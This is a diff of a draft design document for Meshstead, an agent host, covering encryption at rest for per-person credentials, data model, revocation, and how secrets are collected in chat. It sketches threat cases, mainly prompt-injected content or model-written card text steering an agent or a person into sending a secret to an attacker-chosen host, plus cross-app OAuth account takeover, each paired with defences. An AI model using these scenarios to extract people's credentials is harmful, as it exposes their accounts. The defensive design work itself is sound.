@@ -1,700 +1,815 @@
 # Meshstead: per-person connections and secrets (design)
 
-Status: draft for review, 2026-11-15. Docs only. It builds on main design §8 ("Credentials"), roadmap §2
-(`manage_connections`), §3a (who may approve), M1c and M3, skills §6 and §10.7, deployment §5–§6 and dev
-workspaces §6. Where this changes an earlier spec, the change is named in §13.
+Status: revision 3, 2026-11-15, after design review 1 (`.superpowers/design-review-1.md`: approve after named
+fixes). Finding ids from that review (C-1, I-5, M-9 …) are cited where a section changed. Docs only. It
+builds on main design §8 ("Credentials"), roadmap §2 (`manage_connections`), roadmap §3a (who may approve),
+M1c and M3, skills §6 and §10.7, deployment §5–§6 and dev workspaces §6. Changes to earlier specs: §13.
+Rulings with their reasons and cost if wrong: §15. Owner-only questions: the end.
 
 ## Why
 
 An agent that can read your mail, keep your calendar and run your scripts is the reason to run one. The
-hard part has been getting a credential to it. In other agent hosts people hand over secrets by copying
-them from a password manager into a config file over ssh, or by pasting them into chat, where they end up
-in the transcript, the model provider's logs and every backup. Getting a Google OAuth client at all means
-an afternoon in a cloud console. Meshstead makes the **smooth path the safe path**:
+hard part has been getting a credential to it. In other agent hosts people copy secrets from a password
+manager into a config file over ssh, or paste them into chat, where they end up in the transcript, the model
+provider's logs and every backup. Getting a Google OAuth client at all means an afternoon in a cloud console.
+Meshstead makes the **smooth path the safe path**:
 
-- An agent that needs a credential asks for it in the chat. A secure card collects it, and the value goes
-  from the browser to the core and nowhere else.
-- Mail and calendar have a guided setup that works for a self-hoster with no prior Google console
-  experience, and an easy non-OAuth default where the provider has one.
-- Every credential belongs to one person, is used only in turns that person speaks (or delegated), and is
-  never seen by any model.
+- An agent that needs a connection asks for it in the chat; a card takes the person to a page on Meshstead's
+  own address, and the secret goes from the browser to the core and into no transcript, prompt or log.
+- Mail and calendar have a guided setup a self-hoster can follow with no Google console experience, and an
+  easy non-OAuth default where the provider has one.
+- Every credential belongs to one person, is used only in turns that person speaks (or explicitly
+  delegated), and is never handed to a model.
 
-**Owner rulings this design builds on (not reopened):** a connection is owned by exactly one person. The
-model never holds a secret: tools resolve the account from who is speaking, never from a skill, note,
-message or tool result. Sandbox runs and agent-written MCP servers get only the speaker's (or delegated)
-secrets, as environment variables of that child process, minted per run. The circle owns model provider
-keys. Mail and calendar connections for one person come first and a second person's later, through the
-same model. Production-grade safety floor.
+**Owner rulings this design builds on (not reopened):** a connection is owned by exactly one person. The model
+never holds a secret: tools resolve the account from who is speaking, never from a skill, note, message or
+tool result. Sandbox runs and agent-written MCP servers get only the speaker's (or delegated) secrets, as
+environment variables of that child process, minted per run. The circle owns model provider keys. One
+person's mail and calendar come first and a second person's later, through the same model.
+Production-grade safety floor.
 
-**Goals.** (1) The in-chat card and the guided connect are the normal way in. (2) No plaintext secret in
-any stored record, event, message, log line, span, prompt, backup without its key, or process argument.
-(3) Losing the key costs reconnecting, never data. (4) Prompt-injected content can't spend a credential
-without a person seeing exactly what will happen.
+**Goals.** (1) The connect card and the guided setup are the normal way in. (2) No plaintext secret in any
+stored record, event, message, log line, span, prompt, backup without its key, or process argument. (3)
+Losing the key costs reconnecting, never data. (4) Prompt-injected content can't spend a credential without a
+person seeing exactly what will happen.
 
-**Non-goals.** End-to-end encryption against the install's own operator (background jobs need tokens while
-the owner sleeps). A general secrets manager. Write egress for git (dev workspaces §6 keeps that design).
+**Non-goals.** End-to-end encryption against the install's own operator (jobs need tokens while the owner
+sleeps). A general secrets manager. Write egress for git (dev workspaces §6 keeps that).
 
-**Anti-goals.** A secret in the transcript "just this once". An account chosen by the model. A credential
-that outlives its stated lifetime because cleanup failed silently. A setup path that only its author can
-follow.
+**Anti-goals.** A secret in the transcript "just this once". An account chosen by the model. A credential that
+outlives its stated lifetime because cleanup failed silently. A setup path only its author can follow.
+
+## 0. What exists today (checked against `src/` and `deploy/` at origin/dev 979eb20)
+
+Planning must not assume more than this.
+
+- **Exists:** arguments scrubbed before storage (`DecideNextHandler` → `SecretForms.Scrub`) with the
+  fail-closed `Unchecked` path; `IKnownSecrets` (provider keys, sandbox token); `web_fetch`'s
+  `KeyShapes.Carries` and `GuardedConnector`/`UrlGuard` (public addresses only); `ScrubbingChatClient`;
+  `Telemetry.cs` (path, query, user agent dropped; outgoing HTTP untraced; exception type only); provider
+  keys under ASP.NET Data Protection with the ring in `/data/keys`, which `deploy/backup.sh` writes beside the
+  dump; approvals that park the turn with a per-card audience; `ReadPrivate` derived from history, steps and
+  the summary; `TurnOutputs.For` **narrowing** a private-read turn's outputs to those who may see the source
+  (not refusing them); `ThreadEraser` (which tombstones the stream); `RoomAudit`; the sandbox (uid 10001,
+  `NetworkMode = "none"`, long-lived per-workspace containers).
+- **Does not exist:** antiforgery tokens (the API's only CSRF defence is the `meshstead.auth` cookie's
+  `SameSite=Lax`); a session id (the Identity cookie is stateless, 30 days, sliding); step-up, `auth_time` or
+  a user-verification setting; the `meshstead` CLI, `install`, `doctor`, scripted restore (restore is five
+  manual commands in the README); hashed tokens (the setup token is compared as issued with
+  `FixedTimeEquals`; the sandbox token is a plain environment variable on both sides); TLS between core and
+  sandbox (`http://sandbox:8090` with a bearer token); a one-shot run container (`RunRequest` is `Command,
+  Stdin, TimeoutSeconds, Checkpoint, CommandSeconds`); per-run egress; previews; person removal; a memory
+  adapter; Telegram.
+- **Runs on Docker Compose** (`deploy/compose.yaml`; the core container runs as `USER app`, read-only root,
+  only `/data` mounted, on the `default`, `db` and `sandbox` networks); the environment file is `deploy/.env`.
 
 ## 1. Encryption at rest and key policy
 
-**Decision: envelope encryption with one install key-encryption key (KEK) held outside the data volume,
-the database and the backup set; a fresh data key (DEK) per secret version; a printed recovery key as the
-only backup of the KEK.**
+**Decision: envelope encryption under one install key-encryption key (KEK) kept outside the data volume, the
+database and the backup set; a fresh data key (DEK) per secret version; a recovery key as the KEK's only
+backup.**
 
-- **Construction.** Each secret payload (JSON: tokens, password, file bytes) is encrypted with AES-256-GCM
-  under a random 256-bit DEK used for exactly one encryption, so nonce reuse can't happen. The DEK is
-  wrapped with the KEK (AES-256-GCM, random nonce). Associated data binds the ciphertext to
-  `meshstead.secret.v1 | org | owner | secretId | purpose`, so a ciphertext copied onto another person's
-  record or another purpose fails to decrypt. Each wrapped DEK records its `KekId`. .NET's `AesGcm` only;
-  no custom primitives. One class, `SecretBox`, with its own mutation tests (§10).
+- **Construction** (`SecretBox`, .NET `AesGcm` only). The payload is JSON: the secret material **and its
+  binding** (kind, hosts, provider subject, granted capabilities). It is encrypted with AES-256-GCM under a
+  random DEK used once; the DEK is wrapped with the KEK under its own random nonce, so a blob has two nonces.
+  Associated data is length-prefixed fields, never joined text: format version, org, owner, secret id,
+  purpose, blob version. The resolver uses the binding from the **decrypted payload**; the plain fields on
+  `Connection`/`HeldSecret` are display copies, and a mismatch is refused and audited. So a database writer
+  can neither move a blob to another record nor point a token at another host by editing `Hosts` (I-10). A
+  writer who restores an older blob of the same record gets that record's own older token: accepted, since
+  such a writer can already change roles.
 - **Where the KEK lives.**
 
   | Mode | KEK | Reached by |
   |---|---|---|
-  | Self-host | A 32-byte file `/etc/meshstead/keys/kek-<id>`, mode 0400, service user. Not the environment file (which is in the backup set), not the data volume, not the backup directory. Mounted read-only into the core container as a file, never an environment variable. | Core only. The sandbox user can't enter the directory; `doctor` checks. |
-  | Self-host, later option | The same KEK sealed with systemd credentials to the host's TPM2 (`systemd-creds`). | Stolen disks then don't yield it. |
-  | Hosted cell | A per-cell key in the platform's key service. The cell calls wrap/unwrap; the KEK never enters the cell. | The cell's KMS credential, scoped to its one key. |
-  | Sandbox on a second host | Nothing. It holds no KEK, no DEK, no ciphertext; only a run's minted plaintext, in memory and the run's tmpfs, for the run. | — |
+  | Self-host (today's compose) | A 32-byte file in `/etc/meshstead/keys/` on the host, mode 0400, owned by the uid the core container runs as (the image's `app` user; C1b fixes the uid), bind-mounted read-only at `/run/secrets/meshstead-kek`. Never `deploy/.env`, never `/data`, never the backup directory; excluded by name from deployment §5's "configuration" part. | The core. Not the sandbox container or uid. |
+  | Self-host, later | The same KEK sealed to the host's TPM2 with systemd credentials. | Stolen disks then don't yield it. |
+  | Hosted cell | A per-cell key in the platform's key service; the cell calls wrap/unwrap and never holds it. | The cell's KMS credential, scoped to that key. |
+  | Sandbox on a second host | Nothing: no KEK, DEK or ciphertext; only a run's minted values, in memory and the run's tmpfs, for the run. | — |
 
-  The KEK provider is an interface, `IKeyWrap` (file, later TPM, KMS). That is also the hook for workplace
-  installs that want Vault/OpenBao transit.
-- **Recovery key.** `install` generates the KEK and shows it once as a recovery key (base32 in groups, with
-  the key id and a checksum), with the instruction to keep it in a password manager or on paper. It is the
-  KEK itself, encoded; there is no second wrapping layer to lose. `meshstead secrets recovery-key --show`
-  (service user, interactive confirm) shows it again.
-- **Backups.** The backup set (deployment §5) carries ciphertext and wrapped DEKs (in the database dump)
-  and an index of the `KekId`s it needs. It **never** carries the KEK. Restore on the same host finds the
-  KEK file. Restore on a new host asks for the recovery key of each `KekId` the index lists, or runs with
-  `--without-secrets`, which restores everything else and marks every secret unreadable.
-- **ASP.NET Data Protection** keeps only what it is for: auth cookies and antiforgery. Stored provider keys
-  move into `SecretBox` on first start after the upgrade (decrypt with DP, re-encrypt, delete the DP
-  payload). Then the DP key ring **leaves the backup set**: a stolen backup should not let anyone forge a
-  session cookie for the live install. Restoring without it signs everyone out; passkeys sign them back in.
-- **Rotation.** `meshstead secrets rotate-kek` makes a new KEK, re-wraps every DEK (thousands at most, in
-  batches, resumable), shows the new recovery key, and keeps the old KEK until every DEK is re-wrapped and
-  the operator confirms the new recovery key is saved. Backups made before rotation still need the old
-  recovery key; `doctor` lists which `KekId`s the retained backups need and whether each is on the host.
-  Recommended yearly and after any suspected exposure. DEKs need no schedule: every token refresh writes a
-  new version under a new DEK.
-- **If the KEK is lost.** Every connection shows "needs reconnecting", every provider key "enter it again"
-  (today's `UnreadableKey` behaviour), every held card value is gone. Nothing else is lost: messages,
-  memories, files and settings don't depend on it. This is the designed failure mode, and the recovery-key
-  screen says so in one sentence.
+  `IKeyWrap` (file; later TPM, KMS, Vault/OpenBao transit) is the provider interface.
+- **Creating it on an existing install** (the core can't write outside `/data`): `deploy/keys.sh init`, run
+  once by the operator on the host like `backup.sh` today. It writes the KEK, prints the recovery key (base32
+  groups with the key id and a checksum) and asks the operator to type the last group back before it exits;
+  `keys.sh show` prints it again. The web app never shows the recovery key; Admin → System shows "recovery
+  key confirmed on <date>" or a warning. Until a KEK is present the core keeps provider keys on Data
+  Protection and refuses to store any new secret, saying why. The deployment CLI later absorbs `keys.sh`.
+- **Migration** of provider keys into `SecretBox` happens at the first start that finds a KEK. The Data
+  Protection payload is **kept for one release** so a rollback still reads it, then removed.
+- **Backups.** The database dump carries ciphertext and wrapped DEKs plus an index of the `KekId`s they need;
+  the set never carries the KEK. Restore on the same host finds the file. On a new host the scripted restore
+  (C1b) asks for each needed recovery key, or runs `--without-secrets`, which restores everything else and
+  marks every secret unreadable. The Data Protection ring now guards only the sign-in cookie, so it **leaves
+  the backup set**: a stolen backup must not let anyone forge a cookie for the live install. A restore signs
+  everyone out; passkeys sign them back in.
+- **Two commands for two cases (I-12).** *Rotation* (`keys.sh rotate`, yearly or on a schedule): new KEK,
+  every DEK re-wrapped in resumable batches, new recovery key confirmed, then the old KEK deleted. Backups
+  from before still need the old recovery key; Admin → System lists which. *Exposure* (the KEK, a backup or
+  the database may have leaked): rotation doesn't help, since whoever has the old KEK and a copy has the
+  secrets. The procedure is **revoke and reconnect everything**: a bulk action that revokes every OAuth grant
+  at its provider, marks every connection `needs-reconnect`, deletes every held value and provider key, tells
+  every owner, and then rotates.
+- **If the KEK is lost.** Connections show "needs reconnecting", provider keys "enter it again" (today's
+  `UnreadableKey`), held values are gone. Messages, memories, files and settings don't depend on it.
+- **Fingerprints** shown to an owner are 6 characters of HMAC-SHA256 over the value, keyed by a key derived
+  from the KEK with HKDF (never the KEK itself) and salted per secret (M-9).
 
-**Rejected.**
-- *Keep using Data Protection for connection secrets.* It works today for provider keys, but its key ring
-  also guards sessions, lives in the data volume unencrypted on Linux, and sits in the same backup
-  directory as the dump (`deploy/backup.sh` writes both side by side). Backup separation and KMS wrapping
-  would both be retrofits. Cost if wrong: low; the envelope format is versioned and the old path stays
-  readable during migration.
-- *An external secret store as the default* (Vault/OpenBao, cloud secret managers). Another stateful
-  service to install, unseal, back up and upgrade, for households that run three containers. It stays a
-  plug-in behind `IKeyWrap` for workplaces. Cost if wrong: self-hosters who wanted it wire it in later.
-- *Per-person keys.* The same core decrypts every person's keys for their jobs, so a per-person key adds no
-  confidentiality against the operator or a core compromise; it adds rotation surface. Owner binding comes
-  from the associated data instead. *Person-held keys* (from a passkey's PRF output) are rejected because
-  jobs run while the owner is away. Cost if wrong: a later layer can wrap DEKs under a person key without
-  changing records.
-- *KEK in the environment file.* The environment file is in the backup set and in `podman inspect`.
+**Rejected.** *Data Protection for connection secrets*: its ring guards sign-in, sits unencrypted in the data
+volume and beside the dump; backup separation and KMS wrapping would be retrofits (cost if wrong: low, the
+format is versioned). *An external secret store by default*: another stateful service for a three-container
+household install; it stays a plug-in behind `IKeyWrap`. *Per-person keys*: the same core decrypts every
+person's keys for their jobs, so they add rotation surface, not confidentiality; *person-held keys* (passkey
+PRF) fail because jobs run while the owner is away. *KEK in `deploy/.env`*: it is backed up and visible in
+`docker inspect`.
 
 ## 2. Data model
 
-Marten documents, never events: a secret must be deletable, and an event stream is not. No Wolverine
-message ever carries a secret value (durable envelopes and dead letters store bodies in Postgres): messages
-carry ids only.
+Marten documents, not events: documents are deleted in place, the events of a stream only by tombstoning the
+whole stream, and a secret's life is not a stream's (M-1). No Wolverine message carries a secret value
+(durable envelopes and dead letters keep bodies in Postgres): messages carry ids only.
 
 | Document | Holds | Never holds |
 |---|---|---|
-| `SecretBlob` | Id, OrgId, Owner (person or org), Purpose (`connection`, `held`, `provider`, `oauth-client`), KekId, WrappedDek, Nonce, Ciphertext, Version, CreatedAt | Plaintext. It is its own table, so loading a connection never loads ciphertext. |
-| `Connection` | Id, OrgId, Owner, Kind (`google`, `jmap`, `imap`, `oauth:<provider>`, `token`), Label, Account (address; owner-visible only), Subject (provider account id, for re-consent matching), Hosts (where its secret may be sent), Granted capabilities (§3f), Status (`ok`, `needs-reconnect`, `revoked`, `unreadable`), AccessExpiresAt, LastRefreshAt, LastUsedAt (written at most once a minute), LastErrorClass (enum), SecretBlobId, OAuthClientId | Tokens, password, provider error text. |
-| `HeldSecret` | Id, Owner, Name (env-style), Kind (`text`, `file`), Hosts, Lifetime (`reply`, `chat`), ThreadId, TurnId, ExpiresAt, SecretBlobId | The value. |
-| `OAuthClient` | Id, Provider, ClientId (not secret), SecretBlobId (client secret), CreatedBy, SelfTestedAt | — |
-| `OAuthPending` | Hash of the state, PKCE verifier, Person, hash of the session id, requested capabilities, card reference, return path, ExpiresAt (10 min). Deleted on first use. | The authorization code (never stored). |
-| `Delegation` | Id, ConnectionId, Owner, Delegate (person or room), Capabilities, ExpiresAt, CreatedAt, RevokedAt/By | — |
-| `RunGrant` | Person, ConnectionId or HeldSecretId, Capability, TurnId, RunId, ExpiresAt (at most the run's budget) | The value. |
-| `ConnectionUse` | ConnectionId, TurnId, Tool, Capability, Speaker, Delegated (bool), At. Kept 90 days. | Arguments, content. |
-| `ConnectionAudit` | Id, OrgId, ConnectionId, Owner, Actor, Kind (`added`, `widened`, `narrowed`, `replaced`, `delegated`, `delegation-ended`, `revoked`, `needs-reconnect`, `held-provided`, `held-erased`, `kek-rotated`), At | Names, addresses, labels, scopes text, values. Ids and enums, as `RoomAudit`. |
+| `SecretBlob` | Id, OrgId, Owner (person or org), Purpose (`connection`, `held`, `provider`, `oauth-client`), KekId, WrappedDek, WrapNonce, PayloadNonce, Ciphertext, Version, CreatedAt | Plaintext. Its own table. Older versions are deleted in the commit that writes a new one (M-7). |
+| `Connection` | Id, OrgId, Owner, Kind (`google`, `jmap`, `imap`, `oauth:<provider>`), Label, Account (owner-visible only), display copies of Subject, Hosts and Granted capabilities (§3f), Status (`ok`, `needs-reconnect`, `revoking`, `revoked`, `unreadable`), AccessExpiresAt, LastRefreshAt, LastUsedAt (at most once a minute), LastErrorClass, SecretBlobId, OAuthClientId | Tokens, passwords, provider error text. |
+| `HeldSecret` (C6) | Id, OrgId, Owner, Name, Kind (`text`, `file`), display copy of Hosts, Lifetime (`reply`, `chat`), ThreadId, TurnId, ExpiresAt, SecretBlobId | The value. |
+| `OAuthClient` | Id, Provider, ClientId, SecretBlobId, CreatedBy, SelfTestedAt | — |
+| `OAuthPending` | Hash of the state, PKCE verifier, Person, hash of the flow cookie (§4), capabilities, card reference, return path, ExpiresAt (10 min). Deleted on use. | The authorization code. |
+| `ConnectLink` | Hash of the nonce, intended Person, purpose (card, setup link, reconnect), card reference, ExpiresAt, UsedAt | — |
+| `Delegation` | Id, OrgId, ConnectionId, Owner, Delegate (person or room), Capabilities, ExpiresAt, PausedUntilConfirmed, CreatedAt, RevokedAt/By | — |
+| `RunGrant` (C6) | Person, ConnectionId or HeldSecretId, Capability, TurnId, RunId, ExpiresAt (≤ the run's budget) | The value. |
+| `ConnectionUse` | ConnectionId, TurnId, Tool, Capability, Speaker, Delegated, At. Kept 90 days. | Arguments, content. |
+| `ConnectionAudit` | Id, OrgId, ConnectionId, Owner, Actor, Kind, At. Ids and enums only, kept like `RoomAudit` (after deletion, no expiry). | Names, addresses, labels, scopes text, values. |
+| `StepUpChallenge` (§5) | Person, ActionHash, Challenge, ExpiresAt (2 min), UsedAt | — |
 
 **Retention and erasure.**
-- *Owner or admin removes a connection:* OAuth tokens are revoked at the provider (POST body, never a query
-  string), the `SecretBlob` is deleted, the `Connection` becomes a `revoked` row with no secret (kept 90 days
-  for the use list, then deleted), its delegations and standing rules end, jobs that use it get a notice.
-  For token and password kinds, which can't be revoked from here, the dialog says "Also remove it at
-  <provider>" with a link.
-- *Chat deleted:* its `chat`-lifetime held secrets go in the same erase (`ThreadEraser` gains them). *Room
-  deleted:* the same for every chat. *Turn ended:* `reply`-lifetime secrets are deleted by the handler that
-  writes the turn's end; a sweep removes any past `ExpiresAt` (the backstop).
-- *Person removed* (no removal exists yet; this is a requirement on that design): every connection of
-  theirs is removed as above, every held secret erased, every delegation to or from them ended, in one
-  commit plus the provider revocations as retried messages.
-- *Backups* keep deleted ciphertext for the backup period (`Meshstead:Backup:Days`), decryptable only with
-  the KEK. The delete dialog says so, as the chat delete dialog does today.
+- *Owner or admin removes a connection (I-8):* status `revoking` at once (the resolver refuses it from that
+  commit), its delegations and standing rules end, jobs that use it get a notice. A durable
+  `RevokeConnection(id)` message (ids only) decrypts the blob and revokes at the provider (POST body, never a
+  query string), retrying with backoff for up to 24 hours. On success, or at the deadline, the blob is
+  deleted and the row becomes `revoked` (kept 90 days for the use list). If revocation never succeeded, the
+  owner is told "remove it at Google too", with the link. Token and password kinds can't be revoked from here:
+  the blob goes at once and the dialog says "also remove it at <provider>".
+- *Chat or room deleted:* `chat`-lifetime held values go in the same erase (`ThreadEraser`). *Turn ended:*
+  `reply`-lifetime values are deleted on **every** end of a turn (completed, failed, timed out, sent away,
+  passed, skipped, abandoned), with an `ExpiresAt` sweep as the backstop.
+- *Person removed* (no removal exists; requirement on that design): every connection removed as above, every
+  held value erased, every delegation to or from them ended.
+- `CheckConnection` and `RevokeConnection` for a connection that no longer exists do nothing (M-13).
+- *Backups* keep deleted ciphertext for `Meshstead:Backup:Days`, readable only with the KEK; the delete dialog
+  says so.
 
 ## 3. Getting a credential in
 
-Several ways in, one store. All of them end in a `SecretBlob` written by an HTTP endpoint inside one Marten
-transaction, never by a message handler.
+Every way in ends in a `SecretBlob` written by an HTTP endpoint inside one Marten transaction, never by a
+message handler. **Every secret route** (value submission, connect-page Continue, OAuth client entry, setup
+links, step-up) requires a custom request header (`X-Meshstead-Request: 1`) and `Origin` equal to `PublicUrl`
+or `Sec-Fetch-Site: same-origin`, and takes a JSON body (a file as base64 inside it), never multipart or a form,
+so no cross-site page can submit one without a CORS preflight the core refuses (I-3). Dev-workspace previews,
+when they exist, must be on a different registrable domain from `PublicUrl` (a requirement on dev workspaces
+§7). Request bodies are read raw (no model binding, so no validation message can echo a value), and HTTP
+logging never covers these routes.
 
-### 3a. The in-chat card (`ask_for_credential`)
+### 3a. Entering a token on My connections (C2b)
 
-A tool offered whenever the agent has a tool that can use a credential. Arguments: `name` (`^[A-Z][A-Z0-9_]{1,63}$`,
-not `PATH`, `HOME`, `LD_*`, `MESHSTEAD_*` or another reserved name), `service` (shown), `why` (shown),
-`kind` (`text`, `file`, or `connect:<provider>`), `hosts` (where it will be sent; 1–5 public host names,
-required for `text` and `file`). Every argument is model-written and is shown as such.
+For providers with a scoped token (Fastmail JMAP) or an app password (IMAP), the person adds the connection on
+My connections: a masked field (`type=password`, `autocomplete=off`, no spellcheck service sees it, show
+toggle, cleared after sending, never in drafts), step-up (§5), then the self-test (§3f). A value under 8
+characters is refused (`SecretForms.MinLength`; shorter values can't be scrubbed, M-11).
 
-1. The call parks the turn like an approval: `CredentialRequested` on the turn stream, with the fields
-   above, Owner = the turn's speaker, Audience = **the speaker alone**, even in a shared room. Others in the
-   room see "Waiting for Jeff" and nothing else. It expires as approval cards do, and **is cancelled when
-   its turn ends**; a value sent after that is refused.
-2. The card, in the speaker's chat, has two visibly separate parts, because the request text is
-   model-written and can phish:
-   - **What Meshstead knows** (server-rendered, fixed layout): the agent, the room, who is asked, the hosts
-     the value will be sent to, and, when the request comes from an extension's declaration (below), that
-     extension and its version. The person may remove hosts, never add them.
-   - **What the agent says**, in a quoted box labelled as the agent's words: `service` and `why`.
-   - Then a masked field, a file picker or a **Connect** button, the lifetime choice (§3c), and Decline. If
-     the turn has read outside content, a banner: "This reply has read mail or pages from outside; check
-     the request was your idea" (§6).
-   - A `text` request whose hosts include a known provider's sign-in domain (`accounts.google.com`,
-     `login.microsoftonline.com`, …) gets no text field: the card offers that provider's Connect instead,
-     so no card ever collects an account password for a provider Meshstead connects by OAuth.
-   - At most 3 credential cards per turn and 10 per chat per hour; beyond that the call fails with the
-     reason.
-   - If the speaker already holds a value of that name whose hosts cover the requested ones, no card is
-     shown and the result says it was already provided. Different hosts always show a card, so a re-request
-     can't steer an existing value to a new host.
-   - **Declared requirements.** An extension (skill script, plugin, MCP server) declares the secrets it
-     needs in its manifest (`requires_secrets: [{name, service, hosts, kind}]`). Running it with a name
-     unset raises the card from the declaration, so the agent never improvises the request.
-3. The browser sends the value with a plain `fetch` to `POST /api/me/credential-requests/{turn}/{call}`
-   (multipart for a file, 64 KB cap). Not SignalR, not a chat message, not a draft. The endpoint reads the
-   body itself (no model binding, so no validation message can echo it), checks the caller is the card's
-   owner and the card is open, then in one commit: `SecretBox` encrypts, `SecretBlob` and `HeldSecret`
-   (or a `Connection` for "save") are stored, `CredentialProvided(turn, step, call, heldSecretId, name,
-   lifetime)` is appended, and the same resume message an approval cascades is sent, with ids only.
-   Saving as a connection needs step-up (§5); the other two lifetimes don't.
-4. The agent's tool result is fixed text: `Jeff provided FASTMAIL_TOKEN for this reply. Name it in
-   "credentials" on terminal or execute_code; you will never see its value.` Declined and expired have
-   their own fixed text. The agent retries its work with `credentials: ["FASTMAIL_TOKEN"]`.
-5. A `connect:<provider>` card opens the bound connect page (§3b) with the card as its return point; the
-   connection is saved by definition, and the card resolves when the callback lands.
+### 3b. The connect card in chat (`connect:<kind>` only until C6)
 
-The input is `type=password` (no spellcheck service sees it), `autocomplete=off`, cleared after sending,
-excluded from any draft saving, with a show toggle. On a phone it is the same card in the PWA; Connect
-navigates in the same tab (pop-ups are blocked on mobile) and returns to the chat. **On a channel that
-can't hold a masked field (Telegram, M2), the card is a link to the bound page**; a value typed into the
-channel is never captured (§3e).
+The tool `request_connection` (offered when the agent has a tool that needs a connection kind the speaker
+lacks) takes `kind` (from the server's list of connectable kinds) and `why`. It parks the turn like an
+approval: `ConnectionRequested` on the turn stream, Owner = speaker, Audience = **the speaker alone**, even in a
+shared room (others see "Waiting for Jeff"). It expires like an approval card and is cancelled when its turn
+ends.
 
-### 3b. The bound connect page (on Meshstead's own origin)
+The card has two visibly separate parts, because model-written text can phish (I-4):
+- **What Meshstead knows** (server-rendered, fixed layout): the agent, the room, who is asked, the provider
+  and the capabilities requested in words, from the server's catalog.
+- **What the agent says**, quoted and labelled: `why`.
+- **Connect** (opens the bound page, §3c) or Decline. The agent's result is fixed text: "Jeff connected
+  Gmail (read)"; "Jeff declined"; "the request expired". The agent never sees an address, token or id.
 
-Every Connect button and every credential link goes first to `{PublicUrl}/connect/{nonce}`, never straight
-to a provider. This is the defence the MCP specification mandates for URL-mode elicitation and the fix for
-cross-app OAuth account takeover (an attacker starts a flow and gets someone else to finish it, binding the
-victim's account to the attacker; in a shared room the link is in front of everyone).
+Rate limits (M-10): 3 cards per turn and 10 per chat per hour; 10 value submissions, 10 connect-page opens,
+5 OAuth starts and 5 step-ups per person per 10 minutes.
 
-- The nonce is 256-bit, single-use, 10 minutes, stored hashed, bound to **one intended person** and to the
-  request (card, setup link, or reconnect). It carries no secret and is not pre-authenticated.
-- The page requires a signed-in session and checks `session.person == nonce.person`; anyone else gets "This
-  link is for someone else" and the attempt is audited. Then it shows, server-rendered: provider,
-  capabilities in words, the asking agent and room, and **Continue**. Only Continue creates the OAuth state
-  (§4) and redirects, so a link can't be prefetched into a consent.
-- A text or file value can be entered on the same page (the Telegram path above).
-- **Setup link for the person who holds the secret.** From a card or My connections, "Ask someone else"
-  makes a link for a named member with a login (never an anonymous link). The holder opens it signed in and
-  enters the value; it becomes **their** connection (one owner), and the page offers them a delegation back
-  to the asker, which they confirm. For circle secrets (an OAuth client secret, a model key), an admin makes
-  the link and the entered value waits in "Approval needed" until an admin approves it with step-up.
+### 3c. The bound connect page (C2c)
 
-### 3c. Lifetime, chosen at entry
+Every Connect button and every link goes first to `{PublicUrl}/connect/{nonce}`, never straight to a provider.
+This is the MCP specification's rule for URL-mode elicitation and the fix for cross-app OAuth account takeover
+(Alice starts a flow, gets Bob to finish it, and binds his account to her; in a shared room the link is in
+front of everyone).
 
-| Choice | Lasts until | Default |
-|---|---|---|
-| **For this reply** | The turn ends (sweep at the turn's maximum life) | **Yes.** Keeping a value is the riskier act, so it is the one a person opts into. |
-| For this chat | The chat is deleted, or 30 days after last use | |
-| Save to my connections | Removed by its owner or an admin | Always, for Connect |
+- The nonce is 256-bit, single use, 10 minutes, stored hashed in `ConnectLink`, bound to **one intended
+  person**, never pre-authenticated, carrying no secret.
+- The page needs a signed-in session and checks `session.person == link.person`; anyone else gets "This link
+  is for someone else", and the attempt is audited. It shows (server-rendered) provider, capabilities, the
+  asking agent and room, and **Continue**. Only Continue (a secret route, §3) creates the OAuth state, so a
+  prefetch or a stray click can't start a consent. The page sends `Referrer-Policy: no-referrer` (M-6).
+- **"Ask someone else"** (from a card or My connections) makes a link for a named member with a login, never
+  an anonymous link. The holder signs in, connects or enters the value, and it becomes **their** connection
+  (one owner); the page offers a delegation back to the asker within §7's limits, which the holder confirms.
+  For circle secrets (an OAuth client secret, a model key) an admin makes the link, and the value waits in
+  "Approval needed" until an admin approves it with step-up.
+- On a channel that can't hold a masked field (Telegram, M2), the card is this link.
 
-A name is looked up narrowest first: reply, then chat, then the speaker's connections, then delegations.
+### 3d. Text and file cards (`ask_for_credential`, C6, when something can use them)
 
-### 3d. One-off file credentials
+Held values are used only by credentialed runs, so this card arrives with them (I-13). Arguments: `name`
+(`^[A-Z][A-Z0-9_]{1,63}$`, not `PATH`, `HOME`, `LD_*`, `MESHSTEAD_*` or another reserved name), `service`,
+`why`, `kind` (`text` or `file`).
 
-A key file, a service-account JSON, an ssh key: the same card with a file picker. Stored as a `HeldSecret`
-of kind `file`. At run time it is written through stdin (never argv) into the run container's tmpfs at
-`/run/meshstead/creds/<NAME>` (0400, uid 10001, noexec), and `NAME` is set to that path. The tmpfs ends with
-the container (§7). An ssh key is accepted and stored, but nothing can use it until ssh egress exists
-(dev workspaces' write egress, or Reach A's runner); the card says so.
+- **Hosts come from the server, not the model (I-4).** A catalog of known services (Fastmail, GitHub, …)
+  supplies the hosts for a named service. A service outside the catalog shows its hosts as "Meshstead does
+  not recognise this address", and a host that appears only in outside content is marked as recipients are
+  (§6). **In a turn that is not clean (§6), a card for a non-catalog host is refused** with "ask again in a
+  fresh message".
+- The field carries a fixed server label: "an API key or token, never an account password". A request whose
+  hosts include a provider sign-in domain, or whose service names a provider Meshstead connects by OAuth, gets
+  no field: the card offers that provider's Connect.
+- **Declared requirements.** An extension declares `requires_secrets: [{name, service, kind}]`; running it
+  with a name unset raises the card from the declaration. The "declared by <extension> v<n>" line appears in
+  the server-rendered half **only for an extension an admin approved by content hash**; others show the
+  request as the agent's.
+- If the speaker already holds that name for the same hosts, no card: the result says it is already
+  provided. Different hosts always show a card.
+- Files: at most 256 KB, stated on the card (M-15). Only kinds something can use are accepted: an ssh key is
+  refused until ssh egress exists (I-13).
+- The agent's result is fixed text: "Jeff provided FASTMAIL_TOKEN for this chat; name it in `credentials`."
 
-### 3e. A secret pasted into a normal message
+### 3e. Lifetime of a held value (C6)
 
-- **Web.** The composer runs the same shape check as `KeyShapes` before sending; the server repeats it as
-  the authority. On a match the message is **not stored**; the client shows "That looks like a password or
-  key. Keep it out of the chat?" with *Save it securely* (opens the §3a card prefilled, lifetime choice,
-  and the message is stored with the value replaced by `[a key, saved as NAME]`), *Edit*, and *Send as
-  text* (false positives: hashes, ids). An exact match of a secret the install already holds is never
-  stored, with no override.
-- **A channel that already handed the text to a third party** (Telegram, M2): the core stores and prompts
